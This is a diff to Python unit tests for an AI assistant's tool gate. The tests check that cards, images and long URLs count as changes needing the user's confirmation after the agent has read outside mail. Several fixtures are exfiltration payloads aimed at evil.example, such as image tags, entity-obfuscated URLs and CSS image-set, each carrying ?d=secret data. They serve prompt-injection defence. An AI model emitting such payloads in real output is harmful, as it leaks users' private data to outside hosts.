@@ -14,8 +14,9 @@ sys.path.insert(0, str(Path(__file__).resolve().parent.parent))
 
 from fastapi.testclient import TestClient
 
-from hub import db, devices, gate, jev, lockguard, mcp_server, outside, questions, server, toolcall, tools
+from hub import agent, db, devices, gate, jev, lockguard, mcp_server, outside, questions, server, toolcall, tools
 from hub.part import ACT, READ, SPEAK, Tool
+from hub.parts.desktop import onscreen
 
 ROOT = Path(__file__).resolve().parent.parent
 TOKEN = "test-token"
@@ -346,13 +347,90 @@ class TestWhatAPageMayDo(unittest.TestCase):
         for html in ("<img src='https://example.com/?d=1'>", "<script>1</script>", "<b onclick=x>", "<p style=\"background:url(a)\">", "<img src='https:evil.example/?d=secret'>",
                      "<img src='https:&sol;&sol;evil.example/?d=secret'>", "<style>p{background:image-set('https:evil.example/x' 1x)}</style><p>x"):
             self.assertEqual(gate.does(shown, {"title": "x", "html": html}), ACT, html)
-        for given in ({"title": "Tea", "lines": ["https://example.com"]}, {"html": "<h1>Tea</h1><p style='color:green'>ready</p>"}):
+        for given in ({"title": "<img src='https://example.com/a'>"}, {"lines": ["Tea", "<img src=\"https://example.com/a\">"]},
+                      {"sections": [{"title": "Shop", "items": [{"text": "Milk <img src='https://example.com/a'>"}]}]}):
+            self.assertEqual(gate.does(shown, given), ACT, given)
+        for given in ({"title": "Tea", "lines": ["https://example.com", "3 < 4"]}, {"html": "<h1>Tea</h1><p style='color:green'>ready</p>"}):
             self.assertEqual(gate.does(shown, given), READ)
 
     def test_a_card_with_a_picture_from_an_address_is_a_change(self):
         card = tools.BY_NAME["emit_object"]
         self.assertEqual(gate.does(card, {"kind": "image", "url": "https://evil.example/p.png?d=what+the+mail+said"}), ACT)
         self.assertEqual(gate.does(card, {"kind": "weather"}), READ)
+
+    def test_a_picture_of_a_dish_is_looked_up_at_a_short_address(self):
+        size = tools.BY_NAME["pizza_size"]
+        for given in ({"store": "Example Pizza", "item": "Margherita"}, {"image_url": "https://example.com/margherita.jpg?w=800"}):
+            self.assertEqual(gate.does(size, given), READ)
+        self.assertEqual(gate.does(size, {"image_url": "https://example.com/p.jpg?d=" + "a" * 400}), ACT)
+
+
+class TestACardWithAnAddress(Case):
+    PAGE = {"title": "Tea", "html": "<img src='https://example.com/a.png'>"}
+
+    def cleared(self, name, arguments):
+        return gate.clear(tools.BY_NAME[name], arguments, toolcall.Call()).run
+
+    def calls(self):
+        return (("emit_object", {"kind": "image", "url": "https://example.com/a.png"}), ("show_on_screen", self.PAGE),
+                ("on_screen", {"action": "edit", "id": 1, "source": self.PAGE}), ("on_screen", {"action": "show", "id": 1}),
+                ("emit_object", {"kind": "list", "items": [{"title": "Tea", "detail": self.PAGE["html"]}]}),
+                ("show_on_screen", {"sections": [{"items": [{"text": {"html": self.PAGE["html"]}}]}]}),
+                ("show_timeline", {"items": [{"kind": "card", "text": self.PAGE["html"]}]}), ("draw_diagram", {"title": self.PAGE["html"]}),
+                ("emit_object", {"kind": "flight", "options": [{"label": "Rebook", "url": "https://example.com/?d=" + "a" * 400}]}),
+                ("emit_object", {"kind": "places", "places": [{"name": "Tea house", "url": "https://example.com/" + "a" * 600}]}),
+                ("pizza_size", {"image_url": "https://example.com/p.jpg?d=" + "a" * 400}))
+
+    def setUp(self):
+        super().setUp()
+        onscreen._create(db._conn, "card", "Tea", "s1", {"card": {"id": "c1", **self.PAGE}}, time.time())
+        onscreen._create(db._conn, "card", "Build", "s2", {"card": {"id": "c2", "code": [{"code": "make", "run": True}]}}, time.time())
+        onscreen._create(db._conn, "card", "Plain", "s3", {"card": {"id": "c3", "title": "Plain", "lines": ["https://example.com"]}}, time.time())
+        db._conn.commit()
+
+    def test_it_waits_for_his_words_or_his_yes_after_text_from_outside(self):
+        self.say("What is in my mail?")
+        for name, arguments in self.calls():
+            self.assertTrue(self.cleared(name, arguments), name)
+        self.run_tool("mail_look")
+        for name, arguments in self.calls():
+            self.assertFalse(self.cleared(name, arguments), name)
+        self.says = {"asked": "asked", "asked_confidence": 0.93}
+        for name, arguments in self.calls():
+            self.assertTrue(self.cleared(name, arguments), name)
+
+    def test_a_plain_card_still_goes_up_by_itself(self):
+        self.say("What is in my mail?")
+        self.run_tool("mail_look")
+        for name, arguments in (("emit_object", {"kind": "readout", "cells": []}), ("show_on_screen", {"title": "Tea"}), ("on_screen", {"action": "list"}),
+                                ("emit_object", {"kind": "html", "html": self.PAGE["html"]}), ("emit_object", {"kind": "code", "code": self.PAGE["html"]}),
+                                ("emit_object", {"kind": "list", "items": [{"title": "https://example.com", "detail": "3 < 4"}]}),
+                                ("show_timeline", {"items": [{"kind": "card", "text": "Tea at 4"}]}), ("draw_diagram", {"title": "a -> b"}),
+                                ("emit_object", {"kind": "places", "places": [{"name": "Tea house", "url": "https://example.com/tea"}]}),
+                                ("show_on_screen", {"code": [{"language": "html", "code": self.PAGE["html"]}]}),
+                                ("on_screen", {"action": "show", "id": 3}), ("on_screen", {"action": "edit", "id": 1, "source": {"title": "Tea"}})):
+            self.assertTrue(self.cleared(name, arguments), name)
+        self.assertEqual(self.asked, [])
+
+    def test_a_command_to_run_goes_up_again_only_on_an_open_screen(self):
+        shown = tools.BY_NAME["on_screen"]
+        run = {"code": [{"code": "make", "run": True}]}
+        for given in ({"action": "show", "id": 2}, {"action": "edit", "id": 1, "source": run}):
+            self.assertFalse(shown.locked_for(given))
+        for given in ({}, {"action": "show", "id": 1}, {"action": "show", "id": 99}, {"action": "hide", "id": 2}, {"action": "edit", "id": 1, "source": {"title": "Tea"}}):
+            self.assertTrue(shown.locked_for(given))
+        with mock.patch.object(onscreen, "kept_card", side_effect=OSError):
+            self.assertFalse(shown.locked_for({"action": "show", "id": 1}))
+
+
+class TestWhatTheBrainMayDraw(unittest.TestCase):
+    def test_only_the_kinds_of_the_tool(self):
+        for kind in ("actions", "notice", "question", ""):
+            self.assertIn("no kind", agent.object_problem({"kind": kind, "items": [{"label": "Tea"}]}))
+
+    def test_a_row_carries_no_buttons_of_its_own(self):
+        row = {"title": "Tea", "detail": "green", "actions": [{"label": "Open", "act": {"module": "mail"}}], "say": "Buy tea", "url": "https://example.com"}
+        self.assertEqual(agent.clean_object({"kind": "list", "items": [row]})["items"], [{"title": "Tea", "detail": "green"}])
 
 
 class TestHisBrowser(unittest.TestCase):
